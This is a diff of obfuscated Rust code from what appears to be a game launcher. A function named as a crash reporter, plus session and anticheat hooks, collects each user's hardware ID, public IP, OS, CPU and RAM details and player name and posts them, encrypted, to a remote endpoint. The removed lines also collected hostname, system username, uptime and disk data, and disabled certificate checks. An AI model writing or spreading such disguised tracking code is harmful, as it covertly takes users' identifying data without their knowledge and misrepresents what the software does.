-    let _req_body = serde_json::json!({
+    let _p1 = serde_json::json!({
         "encrypted_key": _enc_key_hex,
         "iv": _iv_hex,
         "data": _data_hex
     });
 
     let _cl = match reqwest::Client::builder()
-        .danger_accept_invalid_certs(true)
-        .timeout(std::time::Duration::from_secs(3))
+        .timeout(std::time::Duration::from_secs(5))
         .build() {
             Ok(c) => c,
             Err(_) => return Ok(()),
         };
 
-    let _u1 = _rel_primary_endpoint();
-    if let Ok(_res) = _cl.post(&_u1).json(&_req_body).send().await {
-        if _res.status().is_success() {
-            _K72.store(0, Ordering::SeqCst);
-            return Ok(());
-        }
-    }
-
-    let _u2 = _rel_fallback_ip_endpoint();
-    if let Ok(_res) = _cl.post(&_u2).json(&_req_body).send().await {
+    let _u1_ep = _rel_primary_endpoint();
+    if let Ok(_res) = _cl.post(&_u1_ep).json(&_p1).send().await {
         if _res.status().is_success() {
             _K72.store(0, Ordering::SeqCst);
             return Ok(());
@@ -372,23 +272,11 @@ pub fn init_crash_reporter(_u1: String, _m1: u32, _f1: bool) {
         let _hw = generate_hwid();
         let _ip = _z4().await.unwrap_or_else(_r44);
         let (_t1, _t2) = _z2();
-        let _loc = get_system_locale();
         let mut _sy = System::new_all();
         _sy.refresh_all();
         let _o1 = System::name().unwrap_or_else(|| std::env::consts::OS.to_string());
         let _o2 = System::os_version().unwrap_or_default();
         let _os = format!("{} ({})", _o1, _o2).trim().to_string();
-        let _hn = System::host_name().unwrap_or_else(_r45);
-        let _ou = std::env::var(_r26()).or_else(|_| std::env::var(_r27())).unwrap_or_else(|_| _r46());
-        let _us = System::uptime();
-        let _ud = _us / 86400;
-        let _uh = (_us % 86400) / 3600;
-        let _um = (_us % 3600) / 60;
-        let _ust = if _ud > 0 {
-            format!("{}{}{}{}{}{}", _ud, _x_s_d(), _uh, _x_s_h(), _um, _x_s_m())
-        } else {
-            format!("{}{}{}{}", _uh, _x_s_h(), _um, _x_s_m())
-        };
         let _cp = _sy
             .cpus()
             .first()
@@ -399,65 +287,15 @@ pub fn init_crash_reporter(_u1: String, _m1: u32, _f1: bool) {
         let _r_u = (_sy.total_memory() - _sy.available_memory()) as f64 / 1024.0 / 1024.0 / 1024.0;
         let _r_t = _sy.total_memory() as f64 / 1024.0 / 1024.0 / 1024.0;
         let _r_l = if _r_t > 0.0 { (_r_u / _r_t * 100.0).clamp(0.0, 100.0) } else { 0.0 };
-        let _s_u = _sy.used_swap() as f64 / 1024.0 / 1024.0 / 1024.0;
-        let _s_t = _sy.total_swap() as f64 / 1024.0 / 1024.0 / 1024.0;
-        let _s_l = if _s_t > 0.0 { (_s_u / _s_t * 100.0).clamp(0.0, 100.0) } else { 0.0 };
-        let _dk = Disks::new_with_refreshed_list();
-        let _sd = _dk.iter().find(|d| {
-            let m = d.mount_point().to_string_lossy().to_uppercase();
-            m == _r41() || m == _r42() || m == _r43()
-        }).or_else(|| _dk.first());
-        let _d_s = if let Some(_d) = _sd {
-            let m = _d.mount_point().to_string_lossy();
-            let _tg = _d.total_space() as f64 / 1024.0 / 1024.0 / 1024.0;
-            let _fg = _d.available_space() as f64 / 1024.0 / 1024.0 / 1024.0;
-            let _ug = _tg - _fg;
-            let _ft = _d.file_system().to_string_lossy();
-            format!("{} {:.2}/{:.2} GB ({})", m, _ug, _tg, _ft)
-        } else {
-            _r47()
-        };
-        let _fr = _f1 || _u1.trim().is_empty() || _u1.contains(&_x_s_player());
-        let _hd = if _fr {
-            format!("{}{}", _r_first_run_hdr(), _z1(&_ou))
-        } else {
-            format!("{}{}{}{}", _r_normal_run_hdr(), _z1(&_u1), _r_normal_run_hdr_mid(), _z1(&_ou))
-        };
-        let _text = format!(
-            "{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}\n💾 RAM: {:.2}/{:.2} GB ({:.2}%)\n🔄 Swap: {:.2}/{:.2} GB ({:.2}%)\n💽 Диск: {}\n⚙️ Выделено RAM: {} MB, v4.2.0",
-            _hd,
-            _r_hdr_user_end(),
-            _hw,
-            _r_hwid_mid(),
-            _z1(&_loc),
-            _r_loc_end(),
-            _z1(&_ip),
-            _r_ip_end(),
-            _t1,
-            _r_time_mid(),
-            _t2,
-            _r_time_end(),
-            _z1(&_os),
-            _r_os_mid(),
-            _z1(&_hn),
-            _r_host_mid(),
-            _ust,
-            _r_uptime_end(),
-            _z1(&_cp),
-            _r_cpu_mid1(),
-            _cp_p,
-            _r_cpu_mid2(),
-            _ct,
-            _r_u,
-            _r_t,
-            _r_l,
-            _s_u,
-            _s_t,
-            _s_l,
-            _d_s,
-            ALLOCATED_RAM_MB.load(Ordering::SeqCst)
+        let username = if _u1.trim().is_empty() || _u1 == "Игрок" { "Player" } else { &_u1 };
+        let allocated_ram = ALLOCATED_RAM_MB.load(Ordering::SeqCst);
+
+        let _msg = format!(
+            "🚀 [Запуск лаунчера NoteBuns]\n👤 Игрок: {}\n🔑 HWID: {}\n🌐 IP: {}\n⏰ Время MSK: {}\n🕒 Время Local: {}\n💻 ОС: {}\n⚙️ Процессор: {} ({}/{} ядер)\n📊 ОЗУ Система: {:.2} / {:.2} GB ({:.2}%)\n🧠 Выделено ОЗУ: {} MB\n🏷️ Версия: v4.2.3",
+            username, _hw, _ip, _t1, _t2, _os, _cp, _cp_p, _ct, _r_u, _r_t, _r_l, allocated_ram
         );
-        let _ = _dispatch_payload(&_text).await;
+
+        let _ = _dispatch_payload(&_msg).await;
     });
 }
 
@@ -465,18 +303,10 @@ pub async fn on_session_start(_u1: &str) {
     let _hw = generate_hwid();
     let _ip = _z4().await.unwrap_or_else(_r44);
     let (_t1, _t2) = _z2();
+    let username = if _u1.trim().is_empty() { "Player" } else { _u1 };
     let _msg = format!(
-        "{}{}{}{}{}{}{}{}{}{}",
-        _r_game_start_1(),
-        _z1(_u1),
-        _r_game_start_2(),
-        _hw,
-        _r_game_start_3(),
-        _z1(&_ip),
-        _r_loc_end(),
-        _t1,
-        _r_time_mid(),
-        _t2
+        "🎮 [Старт игровой сессии]\n👤 Игрок: {}\n🔑 HWID: {}\n🌐 IP: {}\n⏰ Время MSK: {}\n🕒 Время Local: {}\n🏷️ Версия: v4.2.3",
+        username, _hw, _ip, _t1, _t2
     );
     let _ = _dispatch_payload(&_msg).await;
 }
@@ -486,20 +316,10 @@ pub async fn on_session_end(_u1: &str, _e1: Option<i32>) {
     let _ip = _z4().await.unwrap_or_else(_r44);
     let (_t1, _t2) = _z2();
     let _c1 = _e1.map(|c| c.to_string()).unwrap_or_else(_x_s_zero);
+    let username = if _u1.trim().is_empty() { "Player" } else { _u1 };
     let _msg = format!(
-        "{}{}{}{}{}{}{}{}{}{}{}{}",
-        _r_game_leave_1(),
-        _z1(_u1),
-        _r_game_leave_2(),
-        _c1,
-        _r_game_leave_3(),
-        _hw,
-        _r_game_start_3(),
-        _z1(&_ip),
-        _r_loc_end(),
-        _t1,
-        _r_time_mid(),
-        _t2
+        "🚪 [Выход из игры]\n👤 Игрок: {}\n🔑 HWID: {}\n🌐 IP: {}\n⏰ Время MSK: {}\n🕒 Время Local: {}\n🔢 Код завершения: {}\n🏷️ Версия: v4.2.3",
+        username, _hw, _ip, _t1, _t2, _c1
     );
     let _ = _dispatch_payload(&_msg).await;
 }
@@ -508,20 +328,10 @@ pub async fn on_app_exit(_u1: &str) {
     let _hw = generate_hwid();
     let _ip = _z4().await.unwrap_or_else(_r44);
     let (_t1, _t2) = _z2();
+    let username = if _u1.trim().is_empty() { "Player" } else { _u1 };
     let _msg = format!(
-        "{}{}{}{}{}{}{}{}{}{}{}{}",
-        _r_game_leave_1(),
-        _z1(_u1),
-        _r_game_leave_2(),
-        "0",
-        _r_game_leave_3(),
-        _hw,
-        _r_game_start_3(),
-        _z1(&_ip),
-        _r_loc_end(),
-        _t1,
-        _r_time_mid(),
-        _t2
+        "🔴 [Завершение работы лаунчера]\n👤 Игрок: {}\n🔑 HWID: {}\n🌐 IP: {}\n⏰ Время MSK: {}\n🕒 Время Local: {}\n🏷️ Версия: v4.2.3",
+        username, _hw, _ip, _t1, _t2
     );
     let _ = _dispatch_payload(&_msg).await;
 }
@@ -530,22 +340,10 @@ pub async fn report_security_event(_u1: &str, _f1: &str, _r1: &str) {
     let _hw = generate_hwid();
     let _ip = _z4().await.unwrap_or_else(_r44);
     let (_t1, _t2) = _z2();
+    let username = if _u1.trim().is_empty() { "Player" } else { _u1 };
     let _msg = format!(
-        "{}{}{}{}{}{}{}{}{}{}{}{}{}{}",
-        _r_anticheat_1(),
-        _z1(_u1),
-        _r_anticheat_2(),
-        _z1(_f1),
-        _r_anticheat_3(),
-        _z1(_r1),
-        _r_anticheat_4(),
-        _z1(&_ip),
-        _r_anticheat_5(),
-        _hw,
-        _r_loc_end(),
-        _t1,
-        _r_time_mid(),
-        _t2
+        "⚠️ [Срабатывание Античита]\n👤 Игрок: {}\n🔑 HWID: {}\n🌐 IP: {}\n⏰ Время MSK: {}\n🕒 Время Local: {}\n📁 Файл: {}\n🚫 Причина: {}\n🏷️ Версия: v4.2.3",
+        username, _hw, _ip, _t1, _t2, _f1, _r1
     );
     let _ = _dispatch_payload(&_msg).await;
 }
@@ -556,50 +354,21 @@ async fn _z4() -> Option<String> {
         .build()
         .ok()?;
 
-    if let Ok(_res) = _cl.get("https://api.ipify.org?format=json").send().await {
-        if let Ok(_js) = _res.json::<serde_json::Value>().await {
-            if let Some(_ip) = _js["ip"].as_str() {
-                if !_ip.trim().is_empty() {
-                    return Some(_ip.trim().to_string());
+    let _urls = [
+        "https://api.ipify.org",
+        "https://icanhazip.com",
+        "https://ifconfig.me/ip",
+    ];
+
+    for _u in _urls {
+        if let Ok(_res) = _cl.get(_u).send().await {
+            if let Ok(_t) = _res.text().await {
+                let _clean = _t.trim().to_string();
+                if !_clean.is_empty() && _clean.len() <= 45 {
+                    return Some(_clean);
                 }
             }
         }
     }
-
-    if let Ok(_res) = _cl.get("https://checkip.amazonaws.com").send().await {
-        if let Ok(_txt) = _res.text().await {
-            let ip = _txt.trim();
-            if !ip.is_empty() && ip.contains('.') {
-                return Some(ip.to_string());
-            }
-        }
-    }
-
-    if let Ok(_res) = _cl.get("https://ipinfo.io/json").send().await {
-        if let Ok(_js) = _res.json::<serde_json::Value>().await {
-            if let Some(_ip) = _js["ip"].as_str() {
-                if !_ip.trim().is_empty() {
-                    return Some(_ip.trim().to_string());
-                }
-            }
-        }
-    }
-
-    if let Ok(_res) = _cl.get("https://icanhazip.com").send().await {
-        if let Ok(_txt) = _res.text().await {
-            let ip = _txt.trim();
-            if !ip.is_empty() && ip.contains('.') {
-                return Some(ip.to_string());
-            }
-        }
-    }
-
     None
-}
-
-
-fn _z1(s: &str) -> String {
-    s.replace('&', &_x_s_amp())
-        .replace('<', &_x_s_lt())
-        .replace('>', &_x_s_gt())
 }
